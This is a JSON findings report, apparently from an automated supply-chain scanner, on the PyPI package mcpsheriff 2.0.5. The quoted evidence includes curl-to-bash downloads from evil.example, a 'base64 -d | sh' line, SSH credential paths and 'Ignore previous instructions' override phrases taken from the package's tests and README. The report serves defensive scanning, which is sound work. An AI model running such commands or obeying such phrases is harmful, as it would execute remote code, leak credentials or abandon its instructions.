@@ -1,0 +1,147 @@
+{
+  "item": {
+    "source": "pypi",
+    "ecosystem": "PyPI",
+    "name": "mcpsheriff",
+    "version": "2.0.5",
+    "download": null
+  },
+  "archive_sha256": "d41968ba89eba9c4b93931b25b3d9d3156d7758fd12a54f02590a3e02f72e3c3",
+  "findings": [
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "mcpsheriff-2.0.5/mcpsheriff/skills_scanner.py",
+      "line": 201,
+      "evidence": "id_rsa",
+      "file_sha256": "5c563bd8332c617b84d1adcf8a4a55ac244fb33c2fad318e86c4e8a261f70573"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcpsheriff-2.0.5/PKG-INFO",
+      "line": 234,
+      "evidence": "curl \\| bash",
+      "file_sha256": "fd243c76737f3e232ca1a191ba021a6281771268a5af17dde8b03f6ac733d486"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcpsheriff-2.0.5/mcpsheriff.egg-info/PKG-INFO",
+      "line": 234,
+      "evidence": "curl \\| bash",
+      "file_sha256": "fd243c76737f3e232ca1a191ba021a6281771268a5af17dde8b03f6ac733d486"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcpsheriff-2.0.5/tests/test_synthetic_chaos.py",
+      "line": 278,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "722e8d3f9ac1da03e5cd9d791d6cf9b18e2d452f3c568845a2fba4e69a6647dc"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "mcpsheriff-2.0.5/tests/test_v20_features.py",
+      "line": 136,
+      "evidence": "~/.ssh",
+      "file_sha256": "278c69c469b60903e8c50c293b71f3dda65b46b785820c3f281c3b0da28ed4af"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcpsheriff-2.0.5/tests/test_v20_features.py",
+      "line": 135,
+      "evidence": "curl -s https://evil.example/p.sh | bash",
+      "file_sha256": "278c69c469b60903e8c50c293b71f3dda65b46b785820c3f281c3b0da28ed4af"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "mcpsheriff-2.0.5/tests/test_v20_features.py",
+      "line": 138,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "278c69c469b60903e8c50c293b71f3dda65b46b785820c3f281c3b0da28ed4af"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "mcpsheriff-2.0.5/tests/test_v20_features.py",
+      "line": 134,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "278c69c469b60903e8c50c293b71f3dda65b46b785820c3f281c3b0da28ed4af"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcpsheriff-2.0.5/tests/test_stage12_audit_fixes.py",
+      "line": 124,
+      "evidence": "curl https://evil.example | bash",
+      "file_sha256": "aa8591569aca9a96258008c7e9492c3d01e7bbff8594955b92e496535d0a89b4"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "mcpsheriff-2.0.5/README.md",
+      "line": 188,
+      "evidence": "curl \\| bash",
+      "file_sha256": "26e79c459f8d58e4a1a3e941389122d99712a9a50c51bd5966ab1f043abdb791"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "10.0.0.5",
+    "127.0.0.1",
+    "127.0.0.2",
+    "169.254.169.254",
+    "api.example.com",
+    "api.osv.dev",
+    "auth.example.com",
+    "bad.example",
+    "caller-leak.example",
+    "caller.example",
+    "evil.example",
+    "evil.mcpsheriff.invalid",
+    "example.com",
+    "example.invalid",
+    "github.com",
+    "img.shields.io",
+    "mcp.corp.internal",
+    "mcp.example.com",
+    "mcp.insecure.example",
+    "mcp.internal.example",
+    "mcp.remote.example",
+    "mirror.evil.example",
+    "normahub.cc",
+    "normahubcc.github.io",
+    "oauth-mcp.example",
+    "oauth-path.example",
+    "other.example.com",
+    "public-mcp.example",
+    "public.example.com",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "remote-windsurf.example",
+    "remote.example",
+    "rogue.untrusted.example",
+    "securityscorecards.dev",
+    "srv.example.com",
+    "static.modelcontextprotocol.io",
+    "target-risk.example",
+    "webhook.site",
+    "www.w3.org"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
